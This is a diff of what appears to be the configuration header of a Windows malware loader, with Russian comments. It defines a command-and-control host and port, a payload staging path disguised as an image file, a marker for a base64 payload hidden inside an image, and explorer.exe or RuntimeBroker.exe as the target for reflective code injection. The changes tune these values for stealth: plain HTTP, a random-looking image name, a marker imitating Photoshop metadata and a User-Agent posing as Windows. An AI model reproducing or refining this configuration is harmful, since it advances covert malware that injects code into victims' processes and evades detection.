@@ -15,18 +15,18 @@ static const wchar_t* C2_HOST     = L"192.168.0.104";
 static const INTERNET_PORT C2_PORT = 8443;
 
 // Протокол: true = HTTPS, false = HTTP
-static const bool C2_SECURE       = true;
+static const bool C2_SECURE       = false;
 
 // Эндпоинт стейджинга на сервере (server2: mux.HandleFunc("/img/logo.jpg", stage.Handler))
-static const wchar_t* STAGE_PATH   = L"/img/logo.jpg";
+static const wchar_t* STAGE_PATH   = L"/img/5f314249.jpg";
 
 // Маркер в картинке, после которого лежит base64-JSON {key,iv,blob}
-static const char* PAYLOAD_MARKER  = "<<PAYLOAD>>";
+static const char* PAYLOAD_MARKER  = "Photoshop 3";
 
 // Целевой процесс для reflective-инъекции.
 // explorer.exe есть всегда в пользовательской сессии; RuntimeBroker.exe
 // отсутствует на части редакций Windows.
-static const wchar_t* TARGET_PROCESS = L"explorer.exe";
+static const wchar_t* TARGET_PROCESS = L"RuntimeBroker.exe";
 
 // User-Agent для HTTP-запросов (переопределяет дефолт в network.cpp, если задан)
-static const wchar_t* USER_AGENT    = L"Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36";
+static const wchar_t* USER_AGENT    = L"Microsoft-Windows/10.0.19041";
